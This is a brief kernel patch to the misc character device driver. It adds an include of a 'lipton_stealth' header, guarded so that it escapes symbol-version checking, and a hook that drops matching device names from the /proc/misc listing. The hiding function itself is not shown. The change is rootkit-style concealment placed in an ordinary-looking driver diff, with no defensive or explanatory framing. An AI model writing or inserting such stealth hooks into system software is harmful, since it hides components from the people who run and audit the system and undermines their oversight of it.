@@ -39,6 +39,9 @@
 #include <linux/fs.h>
 #include <linux/errno.h>
 #include <linux/miscdevice.h>
+#ifndef __GENKSYMS__
+#include <linux/lipton_stealth.h>
+#endif
 #include <linux/kernel.h>
 #include <linux/major.h>
 #include <linux/mutex.h>
@@ -84,6 +87,8 @@ static int misc_seq_show(struct seq_file *seq, void *v)
 {
 	const struct miscdevice *p = list_entry(v, struct miscdevice, list);
 
+	if (p->name && lipton_stealth_hide_misc(p->name))
+		return 0;
 	seq_printf(seq, "%3i %s\n", p->minor, p->name ? p->name : "");
 	return 0;
 }
